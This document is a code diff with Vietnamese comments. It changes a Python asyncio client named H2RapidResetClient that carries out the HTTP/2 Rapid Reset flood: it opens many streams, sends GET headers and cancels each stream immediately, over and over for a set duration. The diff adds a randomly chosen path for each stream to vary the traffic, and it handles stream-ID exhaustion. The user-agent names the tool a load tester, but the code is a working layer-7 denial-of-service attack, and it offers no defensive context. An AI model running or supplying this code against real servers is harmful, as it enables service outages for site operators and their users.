@@ -1,18 +1,25 @@
 import asyncio
+import random
 import ssl
-import h2.connection
+
 import h2.config
+import h2.connection
 import h2.events
 
 
 class H2RapidResetClient:
-    """Client HTTP/2 thực hiện Rapid Reset: mở stream, gửi header, RST ngay lập tức."""
+    """Client HTTP/2 Rapid Reset. Path linh hoạt qua tham số path (str hoặc list)."""
 
-    def __init__(self, host, port, scheme="https", verify_tls=False):
+    def __init__(self, host, port, scheme="https", verify_tls=False, path="/"):
         self.host = host
         self.port = port
         self.scheme = scheme
         self.verify_tls = verify_tls
+        # Chuẩn hóa: luôn là list để random chọn
+        if isinstance(path, str):
+            self.paths = [p.strip() for p in path.split(",") if p.strip()] or ["/"]
+        else:
+            self.paths = list(path) or ["/"]
         self.ctx = self._build_ssl_context() if scheme == "https" else None
 
     def _build_ssl_context(self):
@@ -37,30 +44,31 @@ class H2RapidResetClient:
         await writer.drain()
 
         authority = f"{self.host}:{self.port}"
-        path = "/"
-        headers = [
-            (":method", "GET"),
-            (":authority", authority),
-            (":scheme", self.scheme),
-            (":path", path),
-            ("user-agent", "l7-load-tester/1.0"),
-        ]
-
-        # Mở tối đa stream đồng thời theo giới hạn server
-        active = 0
         end = asyncio.get_event_loop().time() + duration
 
         while asyncio.get_event_loop().time() < end:
+            active = 0
             while active < streams_per_conn:
-                stream_id = conn.get_next_available_stream_id()
-                conn.send_headers(stream_id, headers, end_stream=False)
-                if reset_immediately:
-                    conn.reset_stream(stream_id, error_code=0x8)  # CANCEL
-                active += 1
-                writer.write(conn.data_to_send())
+                # Chọn path ngẫu nhiên mỗi stream để đa dạng hóa
+                path = random.choice(self.paths)
+                headers = [
+                    (":method", "GET"),
+                    (":authority", authority),
+                    (":scheme", self.scheme),
+                    (":path", path),
+                    ("user-agent", "l7-load-tester/1.0"),
+                ]
+                try:
+                    stream_id = conn.get_next_available_stream_id()
+                    conn.send_headers(stream_id, headers, end_stream=False)
+                    if reset_immediately:
+                        conn.reset_stream(stream_id, error_code=0x8)  # CANCEL
+                    active += 1
+                    writer.write(conn.data_to_send())
+                except h2.exceptions.NoAvailableStreamIDError:
+                    break
             await writer.drain()
 
-            # Đọc frame đến từ server để tránh buffer đầy
             try:
                 data = await asyncio.wait_for(reader.read(65535), timeout=0.05)
                 if not data:
@@ -72,8 +80,6 @@ class H2RapidResetClient:
                     await writer.drain()
             except asyncio.TimeoutError:
                 pass
-
-            active = 0  # reset để vòng lặp tiếp tục mở stream mới
 
         writer.close()
         try:
